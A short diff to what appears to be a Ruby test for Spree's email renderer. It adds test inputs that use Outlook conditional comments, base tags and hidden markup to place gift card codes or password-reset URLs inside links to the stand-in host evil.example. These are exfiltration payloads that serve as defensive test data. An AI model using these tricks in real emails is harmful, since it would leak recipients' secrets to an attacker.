@@ -239,6 +239,11 @@ describe Spree::Emails::Renderer do
         "https://<span style=\"display:none;display:inline\">#{'<b>' * 20}{{ gift_card.code }}#{'</b>' * 20}</span>.evil.example",
       'a link on a page with a base address in an always-true Outlook condition' =>
         '<mj-raw><!--[IF !false]><base href="https://evil.example/"><![endif]--><a href="{{ gift_card.code }}">Use</a></mj-raw>',
+      'a link Outlook shows beside a base address only Outlook reads' =>
+        '<mj-raw><!--[if mso]><base href="https://evil.example/"><![endif]-->' \
+        '<!--[if mso]><!--><a href="{{ gift_card.code }}">Use</a><!--<![endif]--></mj-raw>',
+      'text whose line break other clients alone show' =>
+        'https://evil.example/r?u=<!--[if !mso]><!--><div><!--<![endif]-->{{ reset_url }}<!--[if !mso]><!--></div><!--<![endif]-->',
       'a title in the body' => 'https://evil.example/r?u=<title>{{ reset_url }}</title>',
       'a page whose stylesheet runs blocks inline' =>
         '<mj-raw><style>div { display: inline }</style>https://evil.example/r?u=<div>{{ gift_card.code }}</div></mj-raw>',
